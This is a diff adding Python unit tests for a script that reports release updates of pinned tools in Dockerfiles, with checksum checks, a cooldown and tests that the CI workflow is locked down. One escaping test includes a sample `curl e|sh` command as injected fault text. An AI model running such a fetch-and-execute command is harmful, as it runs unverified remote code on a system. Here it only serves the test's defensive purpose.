+ # 6
+ # 7
+ # 8
+-ARG OPENTOFU_VERSION=1.13.11
+-ARG OPENTOFU_SHA256_AMD64={"e" * 64}
+-ARG OPENTOFU_SHA256_ARM64={"f" * 64}
++ARG OPENTOFU_VERSION=1.13.12
++ARG OPENTOFU_SHA256_AMD64={tofu["amd64"]}
++ARG OPENTOFU_SHA256_ARM64={tofu["arm64"]}
+ RUN tofu version
+--- a/deploy/docker/Dockerfile
++++ b/deploy/docker/Dockerfile
+@@ -1,9 +1,9 @@
+ FROM base
+-ARG GH_VERSION=2.106.0
+-ARG GH_SHA256_AMD64={"1" * 64}
+-ARG GH_SHA256_ARM64={"2" * 64}
++ARG GH_VERSION=2.106.1
++ARG GH_SHA256_AMD64={gh["amd64"]}
++ARG GH_SHA256_ARM64={gh["arm64"]}
+ RUN gh version
+ # 1
+ # 2
+ # 3
+-ARG GH_LICENSE_SHA256={"4" * 64}
++ARG GH_LICENSE_SHA256={gh["license"]}
+""",
+        )
+
+    def test_the_report_changes_no_file_of_the_repository_and_goes_to_the_job_summary(self):
+        self.add_release("helm", "3.22.2")
+        self.add_release("gh", "2.106.1")
+        with tempfile.TemporaryDirectory() as tmp:
+            summary = Path(tmp) / "summary.md"
+            _, text = self.run_report(env={report.SUMMARY_ENV: str(summary), report.RUN_ID_ENV: "4711"})
+            self.assertEqual(summary.read_text(encoding="utf-8"), text)
+        self.assertIn("`gh run download 4711 -n tool-pin-patch`", text)
+        self.assertEqual((self.root / SANDBOX).read_text(encoding="utf-8"), SANDBOX_TEXT)
+        self.assertEqual((self.root / DOCKER).read_text(encoding="utf-8"), DOCKER_TEXT)
+        self.assertEqual(sorted(p.name for p in self.root.rglob("*") if p.is_file()), ["Dockerfile", "Dockerfile"])
+
+    def test_a_release_in_the_cooldown_is_shown_with_its_day_and_is_not_in_the_patch(self):
+        # Published on 2026-12-06 at 22:46:42: it leaves the cooldown on 2026-12-13.
+        self.add_release("helm", "3.22.2", published="2026-12-06T22:46:42Z")
+        code, text = self.run_report()
+        self.assertEqual(code, 0)
+        self.assertEqual(self.rows(text)["`helm`"], ["`3.22.1`", "—", "`3.22.2` until 2026-12-13", "—", "—"])
+        self.assertIn("A release moves a pin only when it is 7 days old or more (the cooldown).", text)
+        self.assertIn("1 with a patch release in the cooldown", text)
+        self.assertFalse(self.patch.exists())
+        self.assertEqual(self.fetch.calls, [])
+
+    def test_skip_cooldown_puts_a_young_release_in_the_patch_and_its_row_keeps_the_mark(self):
+        # helm: one hour old, so it leaves the cooldown on 2026-12-14. gh: long out of the cooldown.
+        sums = self.add_release("helm", "3.22.2", published=before_now(hours=1))
+        self.add_release("gh", "2.106.1")
+        code, text = self.run_report("--skip-cooldown")
+        self.assertEqual(code, 0)
+        rows = self.rows(text)
+        # Both pins move. The row of helm shows that its pin moves early.
+        self.assertEqual(rows["`helm`"], ["`3.22.1`", "**`3.22.2`**", "`3.22.2` until 2026-12-14", "—", "—"])
+        self.assertEqual(rows["`gh`"], ["`2.106.0`", "**`2.106.1`**", "—", "—", "—"])
+        self.assertIn("In the patch: `helm`, `gh`.", text)
+        self.assertIn(
+            "The cooldown was off for this run (`--skip-cooldown`): the patch holds each tool with a newer "
+            "patch release.",
+            text,
+        )
+        self.assertIn("remove the part of a tool that must wait.", text)
+        self.assertNotIn("days old or more", text)
+        self.assertIn(f"+ARG HELM_SHA256_AMD64={sums['amd64']}\n", self.patch.read_text(encoding="utf-8"))
+
+    def test_the_markdown_of_a_fault_text_is_escaped(self):
+        # A fault text can come from a host: a redirect address, a reason phrase.
+        self.add_release("helm", "3.22.2")
+        fault = "[Apply](https://e.example/x) `curl e|sh` a\\|b ![i](u) *b* _i_ ~~s~~ <b>"
+        self.fetch.table[release_files("helm", "3.22.2")["amd64"][1]] = OSError(fault)
+        _, text = self.run_report()
+        self.assertIn(
+            "| 3.22.2: OSError: \\[Apply\\](https://e.example/x) \\`curl e\\|sh\\` a\\\\\\|b "
+            "\\!\\[i\\](u) \\*b\\* \\_i\\_ \\~\\~s\\~\\~ &lt;b&gt; |\n",
+            text,
+        )
+
+    def test_a_newer_line_is_in_the_table_and_never_in_the_patch(self):
+        self.write_releases("helm", release("v4.3.3"), release("v4.3.2"), release("v3.22.1"))
+        code, text = self.run_report()
+        self.assertEqual(code, 0)
+        self.assertEqual(self.rows(text)["`helm`"], ["`3.22.1`", "—", "—", "`4.3.3`", "—"])
+        self.assertFalse(self.patch.exists())
+        self.assertEqual(self.fetch.calls, [])
+
+    def test_a_download_that_fails_shows_as_not_checked_and_keeps_the_tool_out_of_the_patch(self):
+        self.add_release("helm", "3.22.2")
+        gh = self.add_release("gh", "2.106.1")
+        self.fetch.table[release_files("helm", "3.22.2")["arm64"][1]] = OSError("HTTP Error 503: <html>busy | later</html>")
+        code, text = self.run_report()
+        self.assertEqual(code, 0)
+        self.assertEqual(self.rows(text)["`helm`"][:4], ["`3.22.1`", "—", "—", "—"])
+        # The text of a fault can have angle brackets and a cell end; as markup the page would drop it.
+        self.assertIn("| 3.22.2: OSError: HTTP Error 503: &lt;html&gt;busy \\| later&lt;/html&gt; |\n", text)
+        # The other tool still moves, and the patch names it alone.
+        self.assertIn("In the patch: `gh`.", text)
+        patch = self.patch.read_text(encoding="utf-8")
+        self.assertIn(f"+ARG GH_SHA256_ARM64={gh['arm64']}\n", patch)
+        self.assertNotIn("HELM", patch)
+        self.assertNotIn(SANDBOX, patch)
+
+    def test_a_sum_that_does_not_agree_shows_as_not_checked_and_keeps_the_tool_out_of_the_patch(self):
+        # yq has no published sum that can disagree: its row is in the next test.
+        for name, version in (("helm", "3.22.2"), ("tofu", "1.13.12"), ("gh", "2.106.1")):
+            self.add_release(name, version, wrong_sum_for="arm64")
+        code, text = self.run_report()
+        self.assertEqual(code, 0)
+        for name, row in self.rows(text).items():
+            if name == "`yq`":
+                continue
+            self.assertEqual(row[1], "—", name)
+            self.assertIn("ValueError: the sha256 of", row[4], name)
+            self.assertIn("is not in the published", row[4], name)
+        self.assertIn("0 can move now", text)
+        self.assertIn("3 not checked", text)
+        self.assertFalse(self.patch.exists())
+
+    def test_the_patch_of_yq_changes_its_version_and_its_source_sum_only(self):
+        yq = self.add_release("yq", "4.54.4")
+        code, text = self.run_report()
+        self.assertEqual(code, 0)
+        self.assertEqual(self.rows(text)["`yq`"], ["`4.54.3`", "**`4.54.4`**", "—", "—", "—"])
+        self.assertEqual(
+            self.patch.read_text(encoding="utf-8"),
+            f"""--- a/deploy/sandbox/Dockerfile
++++ b/deploy/sandbox/Dockerfile
+@@ -1,7 +1,7 @@
+ FROM base
+ ARG KUBECTL_VERSION=1.36.7
+-ARG YQ_VERSION=4.54.3
+-ARG YQ_SOURCE_SHA256={"a" * 64}
++ARG YQ_VERSION=4.54.4
++ARG YQ_SOURCE_SHA256={yq["source"]}
+ ARG HELM_VERSION=3.22.1
+ ARG HELM_SHA256_AMD64={"c" * 64}
+ ARG HELM_SHA256_ARM64={"d" * 64}
+""",
+        )
+
+    def test_a_source_archive_that_fails_shows_as_not_checked_and_keeps_the_tool_out_of_the_patch(self):
+        self.add_release("yq", "4.54.4")
+        self.fetch.table[source_address("yq", "4.54.4")] = OSError("HTTP Error 404: Not Found")
+        code, text = self.run_report()
+        self.assertEqual(code, 0)
+        self.assertEqual(self.rows(text)["`yq`"], ["`4.54.3`", "—", "—", "—", "4.54.4: OSError: HTTP Error 404: Not Found"])
+        self.assertFalse(self.patch.exists())
+
+    def test_a_value_of_another_form_shows_as_not_checked_and_goes_into_no_file(self):
+        self.add_release("helm", "3.22.2")
+        upper_case = {"amd64": "A" * 64, "arm64": "B" * 64}
+        with mock.patch.object(report, "verified_sums", return_value=upper_case):
+            code, text = self.run_report()
+        self.assertEqual(code, 0)
+        row = self.rows(text)["`helm`"]
+        self.assertEqual(row[1], "—")
+        self.assertIn("is no sha256", row[4])
+        self.assertFalse(self.patch.exists())
+
+    def test_a_missing_or_bad_release_list_shows_as_not_checked_and_does_not_fail_the_run(self):
+        (self.releases / "helm.json").unlink()
+        # What `gh api` prints when a call fails.
+        (self.releases / "tofu.json").write_text('{\n  "message": "Server Error"\n}\n', encoding="utf-8")
+        # A list that does not reach the release of the pin.
+        self.write_releases("gh", release("v2.200.0"))
+        yq = self.add_release("yq", "4.54.4")
+        code, text = self.run_report()
+        self.assertEqual(code, 0)
+        rows = self.rows(text)
+        self.assertEqual(rows["`helm`"][:4], ["`3.22.1`", "—", "—", "—"])
+        self.assertTrue(rows["`helm`"][4].startswith("releases: FileNotFoundError"), rows["`helm`"][4])
+        self.assertEqual(rows["`tofu`"][4], "releases: ValueError: the file holds no list of releases")
+        self.assertEqual(rows["`gh`"][4], "releases: ValueError: the release list does not hold the pin 2.106.0")
+        self.assertIn("3 not checked", text)
+        # The tool with a good list still moves.
+        self.assertEqual(rows["`yq`"], ["`4.54.3`", "**`4.54.4`**", "—", "—", "—"])
+        self.assertIn(f"+ARG YQ_SOURCE_SHA256={yq['source']}\n", self.patch.read_text(encoding="utf-8"))
+
+    def test_the_patch_moves_the_sum_of_a_license_text_that_changed(self):
+        gh = self.add_release("gh", "2.106.1")
+        _, text = self.run_report()
+        self.assertEqual(self.rows(text)["`gh`"], ["`2.106.0`", "**`2.106.1`**", "—", "—", "—"])
+        patch = self.patch.read_text(encoding="utf-8")
+        self.assertIn(f"-ARG GH_LICENSE_SHA256={'4' * 64}\n+ARG GH_LICENSE_SHA256={gh['license']}\n", patch)
+
+    def test_the_patch_keeps_the_sum_of_a_license_text_that_did_not_change(self):
+        gh = self.add_release("gh", "2.106.1")
+        text = DOCKER_TEXT.replace("4" * 64, gh["license"])
+        self.assertNotEqual(text, DOCKER_TEXT)
+        (self.root / DOCKER).write_text(text, encoding="utf-8")
+        self.run_report()
+        patch = self.patch.read_text(encoding="utf-8")
+        self.assertIn("+ARG GH_VERSION=2.106.1\n", patch)
+        self.assertNotIn("GH_LICENSE_SHA256", patch)
+
+    def test_a_license_text_that_cannot_be_read_keeps_the_tool_out_of_the_patch(self):
+        self.add_release("gh", "2.106.1")
+        self.fetch.table[license_address("gh", "2.106.1")] = OSError("no such tag")
+        _, text = self.run_report()
+        row = self.rows(text)["`gh`"]
+        self.assertEqual(row[:2], ["`2.106.0`", "—"])
+        self.assertEqual(row[4], "2.106.1: OSError: no such tag")
+        self.assertFalse(self.patch.exists())
+
+    def test_a_missing_license_arg_line_ends_the_run_with_the_reason(self):
+        (self.root / DOCKER).write_text(DOCKER_TEXT.replace(f"ARG GH_LICENSE_SHA256={'4' * 64}\n", ""), encoding="utf-8")
+        code, out = self.run_report()
+        self.assertEqual((code, out), (1, ""))
+        self.assertIn("deploy/docker/Dockerfile has 0 lines `ARG GH_LICENSE_SHA256=<value>`", self.stderr)
+
+    def test_a_long_fault_text_is_cut(self):
+        self.add_release("helm", "3.22.2")
+        self.fetch.table[release_files("helm", "3.22.2")["amd64"][1]] = OSError("x" * 5000)
+        _, text = self.run_report()
+        self.assertEqual(len(self.rows(text)["`helm`"][4]), report.FAULT_CHARS)
+
+    def test_a_dockerfile_that_the_script_cannot_read_ends_the_run_with_the_reason(self):
+        (self.root / DOCKER).unlink()
+        code, text = self.run_report()
+        self.assertEqual((code, text), (1, ""))
+        self.assertIn("tool pin report: cannot read the pins:", self.stderr)
+        self.assertIn("Dockerfile", self.stderr)
+        self.assertFalse(self.patch.exists())
+
+    def test_a_missing_or_double_arg_line_ends_the_run_with_the_reason(self):
+        without = SANDBOX_TEXT.replace(f"ARG HELM_SHA256_ARM64={'d' * 64}\n", "")
+        double = SANDBOX_TEXT + "ARG YQ_VERSION=4.54.3\n"
+        # An ARG line with no value, as a later build stage has it, is not the pin.
+        no_value = SANDBOX_TEXT.replace("ARG OPENTOFU_VERSION=1.13.11\n", "ARG OPENTOFU_VERSION\n")
+        for text, reason in (
+            (without, "deploy/sandbox/Dockerfile has 0 lines `ARG HELM_SHA256_ARM64=<value>`"),
+            (double, "deploy/sandbox/Dockerfile has 2 lines `ARG YQ_VERSION=<value>`"),
+            (no_value, "deploy/sandbox/Dockerfile has 0 lines `ARG OPENTOFU_VERSION=<value>`"),
+        ):
+            (self.root / SANDBOX).write_text(text, encoding="utf-8")
+            code, out = self.run_report()
+            self.assertEqual((code, out), (1, ""), reason)
+            self.assertIn(reason, self.stderr)
+
+    def test_a_pin_that_is_no_version_shows_as_not_checked(self):
+        (self.root / DOCKER).write_text(DOCKER_TEXT.replace("GH_VERSION=2.106.0", "GH_VERSION=v2.106.0"), encoding="utf-8")
+        code, text = self.run_report()
+        self.assertEqual(code, 0)
+        self.assertEqual(
+            self.rows(text)["`gh`"],
+            ["`v2.106.0`", "—", "—", "—", "releases: ValueError: the pin 'v2.106.0' is no version"],
+        )
+
+
+class RealTreeTest(unittest.TestCase):
+    """The table of the script against the files of the tree."""
+
+    def setUp(self):
+        self.texts = {
+            path: (REPO_ROOT / path).read_text(encoding="utf-8") for path in {t["dockerfile"] for t in report.TOOLS}
+        }
+
+    def test_the_report_has_the_four_tools_and_no_kubectl(self):
+        self.assertEqual([t["name"] for t in report.TOOLS], ["helm", "yq", "tofu", "gh"])
+        self.assertEqual(report.ARCHES, ("amd64", "arm64"))
+
+    def test_each_tool_has_its_arg_lines_in_its_dockerfile(self):
+        pins = report.load_pins(self.texts)
+        self.assertEqual(sorted(pins), sorted(t["name"] for t in report.TOOLS))
+        for name, pin in pins.items():
+            self.assertRegex(pin, r"^\d+\.\d+\.\d+$", name)
+        for t in report.TOOLS:
+            version_arg, sha256_args = report.arg_names(t)
+            # One sha256 for each arch, or the one of the source archive.
+            self.assertEqual((version_arg, len(sha256_args)), (f"{t['arg']}_VERSION", len(report.sum_keys(t))))
+            self.assertEqual(len(sha256_args), 1 if t["name"] in SOURCE_TOOLS else len(report.ARCHES), t["name"])
+            for arg in sha256_args:
+                self.assertRegex(self.texts[t["dockerfile"]], rf"(?m)^ARG {arg}=[0-9a-f]{{64}}$")
+
+    def test_each_download_address_is_the_address_of_the_curl_line(self):
+        for t in report.TOOLS:
+            version = f"${{{t['arg']}_VERSION}}"
+            if report.SOURCE_KEY in t:
+                address = t[report.SOURCE_KEY].format(repo=t["repo"], version=version)
+            else:
+                file_name = t["file"].format(version=version, arch="${ARCH}")
+                address = t["url"].format(repo=t["repo"], version=version, file=file_name)
+            self.assertIn(f'"{address}"', self.texts[t["dockerfile"]], t["name"])
+            self.assertTrue(address.startswith("https://"), t["name"])
+
+    def test_each_pin_of_a_license_text_is_the_pin_of_the_curl_line(self):
+        self.assertEqual([t["name"] for t in report.TOOLS if report.license_arg(t)], LICENSE_TOOLS)
+        for t in report.TOOLS:
+            if not report.license_arg(t):
+                continue
+            text = self.texts[t["dockerfile"]]
+            self.assertRegex(text, rf"(?m)^ARG {report.license_arg(t)}=[0-9a-f]{{64}}$")
+            address = t["license"]["url"].format(repo=t["repo"], version=f"${{{t['arg']}_VERSION}}")
+            self.assertEqual(address, LICENSE_ADDRESSES[t["name"]].format(version=f"${{{t['arg']}_VERSION}}"))
+            # The download and the check of its sum are two commands of one line pair.
+            self.assertRegex(
+                text,
+                rf'-o (\S+) "{re.escape(address)}" && \\\n +echo "\$\{{{report.license_arg(t)}\}}  \1" \| sha256sum -c -',
+                t["name"],
+            )
+
+    def test_no_dockerfile_reads_a_release_binary_of_a_source_tool(self):
+        # The pin of such a tool is its source; a release binary beside it would have no pin.
+        for t in report.TOOLS:
+            if report.SOURCE_KEY in t:
+                self.assertNotIn(f"github.com/{t['repo']}/releases/download", self.texts[t["dockerfile"]], t["name"])
+
+    def test_the_cooldown_is_the_number_of_dependabot(self):
+        updates = yaml.safe_load(DEPENDABOT_FILE.read_text(encoding="utf-8"))["updates"]
+        days = [entry["cooldown"]["default-days"] for entry in updates if "cooldown" in entry]
+        self.assertTrue(days)
+        self.assertEqual(set(days), {report.COOLDOWN_DAYS})
+
+    def test_the_docs_state_the_cooldown_of_the_script(self):
+        text = " ".join(TOOL_PIN_DOC.read_text(encoding="utf-8").split())
+        self.assertIn(f"The cooldown is {report.COOLDOWN_DAYS} days", text)
+        self.assertIn(f"-n {report.PATCH_ARTIFACT}", text)
+
+
+class WorkflowTest(unittest.TestCase):
+    @classmethod
+    def setUpClass(cls):
+        cls.document = yaml.safe_load(WORKFLOW_FILE.read_text(encoding="utf-8"))
+        # A bare `on:` key reads as the boolean True (YAML 1.1).
+        cls.on = cls.document.get("on") or cls.document.get(True)
+        cls.job = cls.document["jobs"]["tools"]
+        cls.steps = {step["name"]: step for step in cls.job["steps"]}
+
+    def test_the_job_can_only_read_and_names_no_secret(self):
+        self.assertEqual(self.document["permissions"], {})
+        self.assertEqual(self.job["permissions"], {"contents": "read"})
+        self.assertEqual(self.job["if"], "github.repository == 'gke-labs/kube-agents'")
+        self.assertNotIn("secrets.", json.dumps(self.job))
+        self.assertNotIn("needs", self.job)
+
+    def test_no_env_of_the_job_or_of_the_workflow_gives_a_value_to_each_step(self):
+        # An `env` at one of these levels reaches each step, also the step that runs the script.
+        self.assertNotIn("env", self.job)
+        self.assertNotIn("env", self.document)
+        self.assertNotIn("defaults", self.job)
+        self.assertNotIn("defaults", self.document)
+
+    def test_the_steps_are_the_four_of_the_job(self):
+        self.assertEqual(
+            list(self.steps),
+            ["Checkout", "Read the release lists", "Write the tool report to the job summary", "Keep the patch file"],
+        )
+        for step in self.job["steps"]:
+            self.assertNotIn("continue-on-error", step)
+
+    def test_only_the_step_that_reads_the_release_lists_gets_the_token(self):
+        for name, step in self.steps.items():
+            env = step.get("env", {})
+            if name == "Read the release lists":
+                # The token, and two fixed texts: the GraphQL query and the filter of its answer.
+                self.assertEqual(sorted(env), ["GH_TOKEN", "RELEASES_FILTER", "RELEASES_QUERY"])
+                self.assertEqual(env["GH_TOKEN"], "${{ github.token }}")
+                self.assertNotIn("${{", env["RELEASES_QUERY"] + env["RELEASES_FILTER"])
+            else:
+                self.assertNotIn("github.token", json.dumps(step), name)
+                self.assertNotIn("GH_TOKEN", env, name)
+                self.assertNotIn("GITHUB_TOKEN", env, name)
+
+    def test_the_token_goes_to_one_gh_api_read_for_each_tool_and_to_no_script(self):
+        step = self.steps["Read the release lists"]
+        lines = [line.strip() for line in step["run"].splitlines()]
+        # One `gh` command, a read, in the function; one call of the function for each tool of the script.
+        self.assertEqual(
+            [line for line in lines if re.search(r"\bgh\b", line) and not line.startswith("read_releases ")],
+            ['if ! gh api graphql -f query="$RELEASES_QUERY" -f owner="${2%%/*}" -f name="${2##*/}" \\'],
+        )
+        # The query reads and changes nothing, and the filter gives the four names that the script reads.
+        self.assertTrue(step["env"]["RELEASES_QUERY"].startswith("query("), step["env"]["RELEASES_QUERY"])
+        self.assertNotIn("mutation", step["env"]["RELEASES_QUERY"])
+        for name in ("tag_name", "draft", "prerelease", "published_at"):
+            self.assertIn(f"{name}: .", step["env"]["RELEASES_FILTER"])
+        self.assertEqual(
+            [line for line in lines if line.startswith("read_releases ")],
+            [f"read_releases {t['name']} {t['repo']}" for t in report.TOOLS],
+        )
+        # The whole text of the step: one more line could send the token to another place,
+        # and an `exit` after the `rm` line would make a failed read end the job.
+        self.assertEqual(step["run"], READ_STEP_RUN + "".join(f"read_releases {t['name']} {t['repo']}\n" for t in report.TOOLS))
+        self.assertEqual(sorted(step), ["env", "name", "run"])
+
+    def test_the_script_step_reads_the_lists_and_writes_the_patch_and_the_step_output(self):
+        step = self.steps["Write the tool report to the job summary"]
+        run = " ".join(step["run"].replace("\\\n", " ").split())
+        self.assertIn(
+            'set -- --releases-dir "$RUNNER_TEMP/tool-releases" --patch-output "$RUNNER_TEMP/tool-pins.patch" '
+            '--github-output "$GITHUB_OUTPUT"',
+            run,
+        )
+        self.assertTrue(run.endswith('python3 scripts/tool_pin_report.py "$@"'), run)
+
+    def test_skip_cooldown_is_an_input_of_a_dispatch_and_reaches_the_script_through_a_shell_test(self):
+        skip = self.on["workflow_dispatch"]["inputs"]["skip_cooldown"]
+        self.assertEqual((skip["type"], skip["default"]), ("boolean", False))
+        self.assertIn("security fix", skip["description"])
+        step = self.steps["Write the tool report to the job summary"]
+        # A weekly run has no input: the expression is false there, and the cooldown stays.
+        self.assertEqual(
+            step["env"], {"SKIP_COOLDOWN": "${{ github.event_name == 'workflow_dispatch' && inputs.skip_cooldown }}"}
+        )
+        run = " ".join(step["run"].split())
+        self.assertIn('if [ "$SKIP_COOLDOWN" = "true" ]; then set -- "$@" --skip-cooldown fi', run)
+        self.assertEqual(run.count("--skip-cooldown"), 1)
+        for job in self.document["jobs"].values():
+            for other in job["steps"]:
+                self.assertNotIn("${{", other.get("run", ""))
+
+    def test_the_patch_file_is_kept_only_when_the_script_wrote_one(self):
+        step = self.steps["Keep the patch file"]
+        self.assertEqual(step["if"], "steps.tool-report.outputs.has_patch == 'true'")
+        self.assertEqual(self.steps["Write the tool report to the job summary"]["id"], "tool-report")
+        self.assertEqual(report.PATCH_OUTPUT, "has_patch")
+        self.assertEqual(step["with"]["name"], report.PATCH_ARTIFACT)
+        self.assertEqual(step["with"]["path"], "${{ runner.temp }}/tool-pins.patch")
+        # The same pin of the action as the workflow that already uses it.
+        self.assertIn(f"uses: {step['uses']} # v", ARTIFACT_PIN_FILE.read_text(encoding="utf-8"))
+
+    def test_the_checkout_keeps_no_credential(self):
+        checkout = self.steps["Checkout"]
+        self.assertTrue(checkout["uses"].startswith("actions/checkout@"))
+        self.assertEqual(checkout["with"], {"persist-credentials": False})
+        report_job = self.document["jobs"]["report"]
+        (other,) = [s for s in report_job["steps"] if s.get("uses", "").startswith("actions/checkout@")]
+        self.assertEqual(checkout["uses"], other["uses"])
+
+    def test_the_job_has_a_time_limit(self):
+        self.assertLessEqual(self.job["timeout-minutes"], 60)
+
+
+if __name__ == "__main__":
+    unittest.main()
